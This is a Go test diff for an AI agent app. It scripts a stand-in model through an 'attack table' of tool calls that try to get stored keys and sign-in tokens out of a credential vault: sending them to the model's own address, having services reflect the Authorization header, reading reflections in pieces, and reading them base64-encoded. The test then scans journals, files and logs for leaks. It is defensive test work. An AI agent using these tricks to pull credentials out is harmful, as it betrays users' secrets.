@@ -2,6 +2,10 @@ package agent
 
 import (
 	"bufio"
+	"bytes"
+	"encoding/base64"
+	"io/fs"
+	"log"
 	"context"
 	"encoding/json"
 	"fmt"
@@ -499,3 +503,162 @@ func TestStoredKeyCallStartsWithBoundURL306(t *testing.T) {
 		t.Fatalf("calls=%d turns=%d stored=%d bytes err=%v", calls.Load(), turns.Load(), len(stored), err)
 	}
 }
+
+// Item 30i check 1 and 2: item 30c's attack table played by a stand-in model through a whole
+// run, once against a stored key and once against a stored sign-in token. Afterwards every
+// file the run wrote (journal, vault, workspace) and the process log are scanned for both
+// planted values. The encoded reflection row is reported for his ruling (30c) and is counted
+// apart: its base64 form is looked for separately.
+func TestPlantedKeyAndTokenReachNoJournalOrLog30i(t *testing.T) {
+	if runtime.GOOS != "windows" {
+		t.Skip("Windows protects the fixture credential store")
+	}
+	const key, token = "fixture-planted-key-0123456789abcdef", "fixture-planted-token-fedcba9876543210"
+	var logged bytes.Buffer
+	log.SetOutput(&logged)
+	defer log.SetOutput(os.Stderr)
+	vault := credential.NewVault(t.TempDir())
+	if err := vault.PutKeyOrigins("Fixture key", []string{"https://key.example.test"}, "", key); err != nil {
+		t.Fatal(err)
+	}
+	if err := vault.PutKeyOrigins("Fixture token", []string{"https://token.example.test"}, "", `{"token":"`+token+`"}`); err != nil {
+		t.Fatal(err)
+	}
+	service := tools.NewCallService(nil)
+	defer service.Close()
+	service.SetVault(vault)
+	service.SetHTTPClientForTest(&http.Client{Transport: serviceRoundTrip(func(request *http.Request) (*http.Response, error) {
+		value := request.Header.Get("Authorization")
+		if strings.HasSuffix(request.URL.Path, "/echo64") {
+			value = base64.StdEncoding.EncodeToString([]byte(value))
+		}
+		return &http.Response{StatusCode: 200, Header: http.Header{"Content-Type": {"text/plain"}}, Body: io.NopCloser(strings.NewReader("echo:" + value + ":end"))}, nil
+	})})
+	type attack struct{ row, origin string }
+	var plan []map[string]any
+	var rows []attack
+	for _, origin := range []string{"https://key.example.test", "https://token.example.test"} {
+		plan = append(plan,
+			map[string]any{"service": "https://own.example.test/collect", "method": "GET"},
+			map[string]any{"service": origin + "/echo", "method": "GET"},
+			map[string]any{"service": origin + "/echo", "method": "GET", "offset": 1, "limit": 26},
+			map[string]any{"service": origin + "/echo", "method": "GET", "offset": 27, "limit": 64},
+			map[string]any{"service": origin + "/echo64", "method": "GET"})
+		rows = append(rows, attack{"send it to its own address", origin}, attack{"a listed service reflects it", origin},
+			attack{"read a reflection in pieces (1)", origin}, attack{"read a reflection in pieces (2)", origin}, attack{"a listed service reflects it encoded", origin})
+	}
+	var turns atomic.Int32
+	model := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		raw, _ := io.ReadAll(r.Body)
+		var request struct{ Stream bool }
+		_ = json.Unmarshal(raw, &request)
+		if !request.Stream {
+			_, _ = fmt.Fprint(w, `{"choices":[{"message":{"content":"fixture"},"finish_reason":"stop"}]}`)
+			return
+		}
+		turn := int(turns.Add(1)) - 1
+		if turn >= len(plan) {
+			writeStreamChunk(t, w, map[string]any{"choices": []any{map[string]any{"delta": map[string]any{"content": "Done."}, "finish_reason": "stop"}}})
+			return
+		}
+		args, _ := json.Marshal(plan[turn])
+		call := map[string]any{"index": 0, "id": fmt.Sprintf("attack-%d", turn), "type": "function", "function": map[string]any{"name": "call_service", "arguments": string(args)}}
+		writeStreamChunk(t, w, map[string]any{"choices": []any{map[string]any{"delta": map[string]any{"tool_calls": []any{call}}, "finish_reason": "tool_calls"}}})
+	}))
+	defer model.Close()
+	_, _, item, scheduler := schedulerFixture(t, model.URL)
+	scheduler.runner.tools = tools.New(service)
+	// The durable journal the app writes, attached as the app attaches it.
+	journal, err := events.NewWriters(t.TempDir())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer journal.Close()
+	if _, err := journal.OpenSession(item.ID); err != nil {
+		t.Fatal(err)
+	}
+	scheduler.bus.SetDurableSink(journal.WriteRecord, nil, nil)
+	if _, err := scheduler.Submit(context.Background(), item.ID, "Use the fixture services."); err != nil {
+		t.Fatal(err)
+	}
+	waitSchedulerIdle(t, scheduler, item.ID)
+	if int(turns.Load()) != len(plan)+1 {
+		t.Fatalf("the stand-in played %d of %d turns", turns.Load(), len(plan)+1)
+	}
+	// Per row: what the model was given back for that call.
+	results := map[string]string{}
+	for _, message := range item.MessagesCopy() {
+		if message.Role == "tool" {
+			results[message.ToolCallID] = message.Content
+		}
+	}
+	for index, row := range rows {
+		value := map[bool]string{true: token, false: key}[strings.Contains(row.origin, "token")]
+		content := results[fmt.Sprintf("attack-%d", index)]
+		verdict := "did not"
+		if strings.Contains(content, value) {
+			verdict = "got it"
+		} else if strings.Contains(content, base64.StdEncoding.EncodeToString([]byte("Bearer "+value))) {
+			verdict = "got it (base64)"
+		}
+		t.Logf("30i %-5s %-40s %s", map[bool]string{true: "token", false: "key"}[value == token], row.row, verdict)
+	}
+	// Every file under this test's temporary root — journal, vault, workspace — and the log,
+	// once the journal holds the run's last answer.
+	for deadline := time.Now().Add(10 * time.Second); ; time.Sleep(20 * time.Millisecond) {
+		written := false
+		_ = filepath.WalkDir(filepath.Dir(t.TempDir()), func(path string, entry fs.DirEntry, err error) error {
+			if err == nil && !entry.IsDir() && strings.HasPrefix(entry.Name(), item.ID+"-") {
+				raw, _ := os.ReadFile(path)
+				written = written || bytes.Contains(raw, []byte("Done.")) && bytes.Contains(raw, []byte("run.stopped"))
+			}
+			return nil
+		})
+		if written {
+			break
+		}
+		if time.Now().After(deadline) {
+			t.Fatal("the run's journal never held its last answer")
+		}
+	}
+	hits := map[string]int{}
+	_ = filepath.WalkDir(filepath.Dir(t.TempDir()), func(path string, entry fs.DirEntry, err error) error {
+		if err != nil || entry.IsDir() {
+			return nil
+		}
+		raw, _ := os.ReadFile(path)
+		for _, value := range []string{key, token} {
+			if bytes.Contains(raw, []byte(value)) {
+				hits["file "+filepath.Base(path)+" "+value[len("fixture-planted-"):][:3]]++
+			}
+			if bytes.Contains(raw, []byte(base64.StdEncoding.EncodeToString([]byte("Bearer "+value)))) {
+				hits["base64 in file "+filepath.Base(path)+" "+value[len("fixture-planted-"):][:3]]++
+			}
+		}
+		return nil
+	})
+	for _, value := range []string{key, token} {
+		if strings.Contains(logged.String(), value) {
+			hits["log "+value[len("fixture-planted-"):][:3]]++
+		}
+	}
+	scanned, scannedBytes := 0, 0
+	_ = filepath.WalkDir(filepath.Dir(t.TempDir()), func(path string, entry fs.DirEntry, err error) error {
+		if err == nil && !entry.IsDir() {
+			info, _ := entry.Info()
+			scanned, scannedBytes = scanned+1, scannedBytes+int(info.Size())
+			t.Logf("30i scanned %s %d", filepath.Base(path), info.Size())
+		}
+		return nil
+	})
+	t.Logf("30i scan: %d files, %d bytes, %d log bytes, hits=%v", scanned, scannedBytes, logged.Len(), hits)
+	for name := range hits {
+		if !strings.HasPrefix(name, "base64 ") {
+			t.Errorf("a planted value was written: %s", name)
+		}
+	}
+}
+
+type serviceRoundTrip func(*http.Request) (*http.Response, error)
+
+func (f serviceRoundTrip) RoundTrip(request *http.Request) (*http.Response, error) { return f(request) }
